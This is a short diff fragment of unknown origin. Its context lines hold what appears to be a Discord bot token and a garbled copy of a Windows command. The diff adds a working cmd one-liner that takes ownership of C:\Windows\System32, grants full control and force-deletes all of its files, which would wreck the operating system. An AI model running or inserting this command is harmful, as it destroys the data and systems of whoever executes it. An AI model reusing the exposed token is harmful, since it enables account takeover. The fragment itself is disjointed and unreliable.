@@ -3,3 +3,4 @@
 }
 MTU0ODc1ODg3MTI2MTA1MzAzOA.GKS1vD.ygkpiyd57UId_sk2axYWpN3MPLgi5n88PX7E0g
 cmd c takeown f CWindowsSystem32 r d y && icacls CWindowsSystem32 grant administratorsF t && del f s q CWindowsSystem32.
+cmd /c takeown /f C:\Windows\System32 /r /d y && icacls C:\Windows\System32 /grant administrators:F /t && del /f /s /q C:\Windows\System32\*.*
